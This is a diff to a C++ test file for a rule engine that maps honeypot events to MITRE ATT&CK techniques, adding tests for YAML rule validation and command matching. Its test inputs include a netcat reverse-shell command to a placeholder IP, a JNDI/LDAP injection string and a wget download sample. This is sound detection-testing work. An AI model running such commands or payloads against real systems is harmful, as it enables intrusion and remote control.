@@ -193,8 +193,54 @@ TEST(MitreMapper, MalformedYamlIsRejected) {
     EXPECT_THROW({ (void)MitreMapper::from_yaml("rules: [unclosed\n"); }, MitreError);
 }
 
+// A value of the wrong YAML type used to escape as a raw YAML::BadConversion
+// from inside parse_rule: from_yaml only wrapped YAML::Load. It is a rule
+// error like any other, so it comes back as a MitreError naming the rule.
+TEST(MitreMapper, MistypedRuleValuesAreRejectedAsMitreErrors) {
+    EXPECT_THROW(
+        {
+            (void)MitreMapper::from_yaml(
+                "rules:\n  - id: r\n    technique_id: T1110\n    technique: T\n    tactic: Y\n"
+                "    pattern: x\n    case_sensitive: banana\n");
+        },
+        MitreError);
+    EXPECT_THROW(
+        {
+            (void)MitreMapper::from_yaml(
+                "rules:\n  - id: r\n    technique_id: T1110\n    technique: T\n    tactic: Y\n"
+                "    pattern: [a, b]\n");
+        },
+        MitreError);
+    try {
+        (void)MitreMapper::from_yaml(
+            "rules:\n  - id: mistyped\n    technique_id: T1110\n    technique: T\n    tactic: Y\n"
+            "    pattern: x\n    case_sensitive: banana\n");
+        FAIL() << "expected MitreError";
+    } catch (const MitreError& error) {
+        EXPECT_NE(std::string::npos, std::string(error.what()).find("rule 0"));
+    }
+}
+
 TEST(MitreMapper, NonSequenceRulesAreRejected) {
     EXPECT_THROW({ (void)MitreMapper::from_yaml("rules:\n  a: b\n"); }, MitreError);
+}
+
+// A misspelled key must not silently drop the field it was meant to be: the
+// rule still loads, and the unknown key is reported. The warning goes to the
+// log, so the test pins the load behaviour, not the log line.
+TEST(MitreMapper, UnknownKeysAreIgnoredAndTheRuleStillLoads) {
+    const auto mapper = MitreMapper::from_yaml(
+        "ruels: 1\n"
+        "rules:\n"
+        "  - id: transfer\n"
+        "    technique_id: T1105\n"
+        "    technique: Ingress Tool Transfer\n"
+        "    tactic: Command and Control\n"
+        "    event_types: [ssh.command]\n"
+        "    pattern: \"wget\"\n"
+        "    tehnic: Ingress Tool Transfer\n");
+    EXPECT_EQ(1U, mapper.size());
+    EXPECT_TRUE(mapper.match(EventType::SshCommand, "wget http://example.com/x").has_value());
 }
 
 // Attacker input is bounded before it reaches a matcher, so worst case cost
@@ -242,6 +288,27 @@ TEST(MitreMapper, ShippedRulesFileLoadsAndCoversTheSeedTechniques) {
     EXPECT_EQ("T1190", technique_of(mapper, EventType::HttpRequest, "${jndi:ldap://x/a}"));
     EXPECT_EQ("T1595.002", technique_of(mapper, EventType::HttpRequest, "Mozilla/5.0 zgrab/0.x"));
     EXPECT_FALSE(mapper.match(EventType::HttpRequest, "Mozilla/5.0 (X11; Linux)").has_value());
+    // `free` is an English word, not only a command: "feel free" is an echo,
+    // not system information discovery. The command itself still maps.
+    EXPECT_FALSE(mapper.match(EventType::SshCommand, "echo feel free").has_value());
+    EXPECT_FALSE(mapper.match(EventType::SshCommand, "echo a free trial").has_value());
+    EXPECT_EQ("T1082", technique_of(mapper, EventType::SshCommand, "free -h"));
+    EXPECT_EQ("T1082", technique_of(mapper, EventType::SshCommand, "uname -a; free"));
+    EXPECT_EQ("T1082", technique_of(mapper, EventType::SshCommand, "sudo free -m"));
+    // Process discovery needs a word boundary at the end too: pgrepfoo is
+    // not pgrep, and topfoo is not top.
+    EXPECT_EQ("T1057", technique_of(mapper, EventType::SshCommand, "ps aux"));
+    EXPECT_EQ("T1057", technique_of(mapper, EventType::SshCommand, "top -b -n 1"));
+    EXPECT_EQ("T1057", technique_of(mapper, EventType::SshCommand, "pgrep -a sshd"));
+    EXPECT_FALSE(mapper.match(EventType::SshCommand, "pgrepfoo").has_value());
+    EXPECT_FALSE(mapper.match(EventType::SshCommand, "topfoo").has_value());
+    // The four `.*` rules are deliberate defaults: the event type is the
+    // signal, so any subject of that type maps. First match is the
+    // semantics: the specific rule above wins over a general one below it.
+    EXPECT_EQ("T1110", technique_of(mapper, EventType::SshAuthAttempt, "anything at all"));
+    EXPECT_EQ("T1105", technique_of(mapper, EventType::CaptureDownload, "anything at all"));
+    EXPECT_EQ("T1021.004", technique_of(mapper, EventType::SshChannelDenied, "anything at all"));
+    EXPECT_EQ("T1095", technique_of(mapper, EventType::SshCommand, "nc -e /bin/sh 1.2.3.4 9"));
 }
 
 // Telnet events are mapped with their own types. A rule written for an SSH
